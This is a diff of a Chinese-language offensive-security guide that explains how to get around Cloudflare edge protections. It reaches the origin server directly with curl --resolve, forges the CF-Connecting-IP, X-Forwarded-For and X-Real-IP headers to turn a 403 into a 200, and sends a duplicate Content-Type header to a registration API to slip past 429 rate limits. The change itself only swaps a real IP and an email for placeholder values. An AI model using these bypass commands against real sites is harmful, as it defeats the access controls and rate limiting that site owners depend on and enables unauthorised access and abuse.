@@ -51,8 +51,8 @@ curl -sk -D - --resolve "target.com:443:候选IP" https://target.com/ | head
 
 源站 nginx/后端**只检查头存在与否,不验证真实性** → 403 变 200:
 ```python
-headers = {"Host": "<域名>", "CF-Connecting-IP": "104.21.85.110",
-           "X-Forwarded-For": "104.21.85.110", "X-Real-IP": "104.21.85.110",
+headers = {"Host": "<域名>", "CF-Connecting-IP": "198.51.100.110",
+           "X-Forwarded-For": "198.51.100.110", "X-Real-IP": "198.51.100.110",
            "Origin": "https://<域名>", "Referer": "https://<域名>/",
            "Content-Type": "application/json"}
 ```
@@ -64,7 +64,7 @@ headers = {"Host": "<域名>", "CF-Connecting-IP": "104.21.85.110",
 ```bash
 curl -s -X POST "https://target/api/auth/register" \
   -H "Content-Type: application/json" -H "Content-Type: text/plain" \
-  -d '{"name":"T","email":"<EMAIL-REDACTED>","password":"Pass1234!"}'
+  -d '{"name":"T","email":"x@gmail.com","password":"Pass1234!"}'
 # 429 → 200/422(到达后端) 即成功; 限速窗口仍在, 只适合单发关键请求
 ```
 变体矩阵 + FastAPI `/openapi.json` 快打: `references/cf-edge-bypass-rate-limit.md`
